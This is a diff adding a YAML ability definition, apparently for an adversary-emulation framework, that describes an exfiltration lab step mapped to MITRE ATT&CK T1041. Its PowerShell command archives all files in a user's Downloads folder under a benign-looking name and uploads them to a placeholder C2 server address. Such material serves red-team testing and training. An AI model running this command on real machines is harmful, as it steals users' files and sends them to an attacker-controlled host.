@@ -1,0 +1,36 @@
+- tactic: exfiltration
+  technique_name: Exfiltration Over C2 Channel
+  technique_id: T1041
+  name: Data from staged file (T1074) and Exfiltration over C2 Channel (T1041) Lab
+  description: Compress all data within Download directory and exfiltrate the results.
+  executors:
+  - name: psh
+    platform: windows
+    command: '$ErrorActionPreference=''Stop'';$archive=Join-Path $env:APPDATA ''OfficeSupplies.zip'';try{Write-Host
+      ''[*] Compressing files in Downloads'';Compress-Archive -Path "C:\Users\#{profile_user}\Downloads\*.*"
+      -DestinationPath $archive -Force;Import-Module .\upload.ps1 -Verbose -Force;$null=Invoke-MultipartFormDataUpload
+      -InFile $archive -Uri "#{server}/file/upload" -AgentPaw ''#{paw}'';Write-Output
+      ''[+] Upload completed'';exit 0} catch {Write-Output "[!] Upload failed: $($_.Exception.Message)";exit
+      1}'
+    code: null
+    language: null
+    build_target: null
+    payloads:
+    - upload.ps1
+    uploads: []
+    timeout: 120
+    parsers: []
+    cleanup: []
+    variations: []
+    additional_info: {}
+  requirements: []
+  privilege: ''
+  repeatable: false
+  buckets:
+  - exfiltration
+  additional_info: {}
+  access: {}
+  singleton: false
+  plugin: ''
+  delete_payload: false
+  id: 9a44ec0a-b7e6-48e3-b5b5-355da3641089
